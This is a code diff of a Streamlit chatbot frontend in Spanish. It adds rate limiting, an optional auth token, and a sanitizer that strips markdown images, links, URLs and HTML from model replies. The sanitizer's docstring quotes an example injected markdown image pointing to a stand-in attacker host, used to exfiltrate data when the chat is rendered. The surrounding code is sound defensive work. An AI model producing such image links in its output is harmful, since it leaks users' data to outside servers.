@@ -1,11 +1,11 @@
 import base64
 import json
 import os
+import re
 import time
 import urllib.error
 import urllib.request
 from pathlib import Path
-from uuid import uuid4
 
 import pandas as pd
 import streamlit as st
@@ -14,7 +14,7 @@ DIR = Path(__file__).resolve().parent
 AVATAR = DIR / "componentes" / "sapy.png"
 
 # Backend Node (src/chatbot/server.js)
-CHATBOT_URL = os.getenv("CHATBOT_URL", "http://localhost:3000/api/chat")
+CHATBOT_URL = os.getenv("CHATBOT_URL", "http://127.0.0.1:3000/api/chat")
 CHATBOT_TIMEOUT = 45        # segundos; el servidor corta a Gemini a los 30 s, así que siempre responde antes
 
 
@@ -186,18 +186,23 @@ def construir_contexto(d):
 # Lógica del chatbot: envía la pregunta al servidor Node, que consulta a Gemini
 def responder(historial, pregunta, idioma="es", contexto=""):
     en = idioma == "en"
-    # El servidor guarda el historial por sessionId, por eso no se reenvía `historial`.
-    sesion = st.session_state.setdefault("sapy_session_id", str(uuid4()))
-    peticion = urllib.request.Request(
-        CHATBOT_URL,
-        data=json.dumps({"message": pregunta, "sessionId": sesion, "context": contexto,
-                         "language": idioma}).encode("utf-8"),
-        headers={"Content-Type": "application/json"},
-        method="POST",
-    )
+    # El servidor guarda el historial y es quien crea el sessionId: en la primera pregunta no se manda
+    # ninguno, y después se reutiliza el que devolvió el servidor. Por eso no se reenvía `historial`.
+    cuerpo = {"message": pregunta, "context": contexto, "language": idioma}
+    if st.session_state.get("sapy_session_id"):
+        cuerpo["sessionId"] = st.session_state["sapy_session_id"]
+    headers = {"Content-Type": "application/json"}
+    token = os.getenv("CHATBOT_TOKEN")      # opcional; debe ser el mismo que tiene el servidor
+    if token:
+        headers["X-Chatbot-Token"] = token
+    peticion = urllib.request.Request(CHATBOT_URL, data=json.dumps(cuerpo).encode("utf-8"),
+                                      headers=headers, method="POST")
     try:
         with urllib.request.urlopen(peticion, timeout=CHATBOT_TIMEOUT) as r:
-            return json.load(r).get("reply") or ("I got an empty answer." if en else "No recibí una respuesta.")
+            datos = json.load(r)
+        if datos.get("sessionId"):
+            st.session_state["sapy_session_id"] = datos["sessionId"]
+        return datos.get("reply") or ("I got an empty answer." if en else "No recibí una respuesta.")
     except urllib.error.HTTPError as e:
         try:
             detalle = json.load(e).get("error", "")
@@ -210,6 +215,44 @@ def responder(historial, pregunta, idioma="es", contexto=""):
                 "⚠️ No puedo conectarme al servidor del chatbot. Inícialo con `npm start` en `src/chatbot`.")
     except TimeoutError:
         return "⚠️ The request took too long. Try again." if en else "⚠️ La solicitud tardó demasiado. Intenta de nuevo."
+
+
+# Límite de uso por sesión del navegador. Va aquí y no en el servidor Node porque, en el contenedor,
+# todas las peticiones le llegan desde Streamlit: el servidor no distingue a un usuario de otro.
+MIN_INTERVALO = 2.0     # segundos mínimos entre preguntas
+MAX_POR_VENTANA = 30    # preguntas permitidas por ventana
+VENTANA = 600           # segundos (10 min)
+
+
+def _permitir_pregunta():
+    """True si la sesión puede hacer otra pregunta; registra la marca de tiempo si se permite."""
+    ahora = time.time()
+    marcas = [t for t in st.session_state.get("sapy_marcas", []) if ahora - t < VENTANA]
+    if (marcas and ahora - marcas[-1] < MIN_INTERVALO) or len(marcas) >= MAX_POR_VENTANA:
+        st.session_state["sapy_marcas"] = marcas
+        return False
+    st.session_state["sapy_marcas"] = marcas + [ahora]
+    return True
+
+
+def _limpiar_salida(texto):
+    """
+    Todo lo que se pinta con st.markdown pasa por aquí. Una imagen markdown inyectada
+    (![x](https://atacante/?d=...)) haría que el navegador mande datos a un servidor externo con solo
+    mostrarse, y una liga podría llevar a phishing. Se quitan imágenes, ligas, URLs y HTML.
+    """
+    t = str(texto or "")
+    t = re.sub(r"!\[([^\]]*)\]\([^)]*\)", r"\1", t)                 # imágenes markdown
+    t = re.sub(r"!\[([^\]]*)\]\[[^\]]*\]", r"\1", t)                # imágenes por referencia
+    t = re.sub(r"\[([^\]]+)\]\([^)]*\)", r"\1", t)                  # ligas markdown -> solo el texto
+    t = re.sub(r"^\s*\[[^\]]+\]:\s*\S+.*$", "", t, flags=re.M)      # definiciones de referencia
+    # Solo etiquetas HTML reales (<img ...>, </b>, <!-- -->) y ligas entre < >; un "<" suelto en una
+    # comparación ("margen < 0.5 y alta si > 1") no se toca.
+    t = re.sub(r"<!--.*?-->|</?[a-zA-Z][^<>]{0,500}>", "", t, flags=re.S)
+    t = re.sub(r"<(?:https?|ftp|mailto|file|data|javascript):[^<>\s]*>", "", t, flags=re.I)
+    t = re.sub(r"\b(?:https?|ftp|file|data|javascript):\S+", "[enlace eliminado]", t, flags=re.I)
+    t = re.sub(r"\bwww\.\S+", "[enlace eliminado]", t, flags=re.I)
+    return t.strip()
 
 
 # Interfaz: botón flotante en la esquina y panel de chat
@@ -297,7 +340,7 @@ def mostrar_sapy(idioma, tr, datos):
     datos: lo que el dashboard está mostrando (ver construir_contexto); Sapy responde con eso."""
     if not AVATAR.exists():
         return
-    contexto = construir_contexto(datos)
+    # El contexto se arma solo cuando alguien hace una pregunta (más abajo), no en cada recarga del dashboard.
     avatar_b64 = base64.b64encode(AVATAR.read_bytes()).decode()
     _css(avatar_b64, tr)
     st.session_state.setdefault("sapy_historial", [])
@@ -317,7 +360,7 @@ def mostrar_sapy(idioma, tr, datos):
     def panel():
         with st.container(key="sapy_panel"):
             st.html(f'<div class="sapy-head"><img src="data:image/png;base64,{avatar_b64}">'
-                    f'<div><b>Sapy</b><span>{tr("Tu guía del dashboard de anomalías SAP", "Your guide to the SAP anomaly dashboard")}'
+                    f'<div><b>Sapy</b><span>{tr("Tu guía de Forestia", "Your guide to Forestia")}'
                     '</span></div></div>')
             hist = st.session_state["sapy_historial"]
             mensajes = st.container(height=360, key="sapy_mensajes", border=False)
@@ -337,7 +380,7 @@ def mostrar_sapy(idioma, tr, datos):
                                 st.button(sug, key=f"sapy_sug_{k}", on_click=_pedir, args=(sug,))
                 for m in hist:
                     with st.chat_message(m["rol"], avatar=av if m["rol"] == "assistant" else None):
-                        st.markdown(m["texto"])
+                        st.markdown(_limpiar_salida(m["texto"]))
 
             c1, c2 = st.columns([7, 1], vertical_alignment="bottom", gap="small")
             escrita = c1.chat_input(tr("Pregúntale a Sapy…", "Ask Sapy…"), key="sapy_input")
@@ -354,7 +397,7 @@ def mostrar_sapy(idioma, tr, datos):
                 with mensajes:
                     for m in nuevos:
                         with st.chat_message(m["rol"], avatar=av if m["rol"] == "assistant" else None):
-                            st.markdown(m["texto"])
+                            st.markdown(_limpiar_salida(m["texto"]))
                 st.session_state["sapy_historial"] = (hist + nuevos)[-40:]
                 time.sleep(1.6)
                 st.rerun()                     # recarga la app: el chat se cierra; se puede volver a abrir
@@ -362,10 +405,16 @@ def mostrar_sapy(idioma, tr, datos):
                 sug_slot.empty()
                 with mensajes:
                     with st.chat_message("user"):
-                        st.markdown(pregunta)
+                        st.markdown(_limpiar_salida(pregunta))
                     with st.chat_message("assistant", avatar=av):
-                        with st.spinner(tr("Sapy está pensando…", "Sapy is thinking…")):
-                            texto = responder([m for m in hist if not m.get("fin")], pregunta, idioma, contexto)
+                        if not _permitir_pregunta():
+                            texto = tr("Vas muy rápido. Espera un momento antes de hacer otra pregunta.",
+                                       "You're going a bit fast. Please wait a moment before asking another question.")
+                        else:
+                            with st.spinner(tr("Sapy está pensando…", "Sapy is thinking…")):
+                                contexto = construir_contexto(datos)
+                                texto = responder([m for m in hist if not m.get("fin")], pregunta, idioma, contexto)
+                        texto = _limpiar_salida(texto)
                         st.markdown(texto)
                 hist = hist + [{"rol": "user", "texto": pregunta}, {"rol": "assistant", "texto": texto}]
                 st.session_state["sapy_historial"] = hist[-40:]      # lo que se ve; al modelo van menos
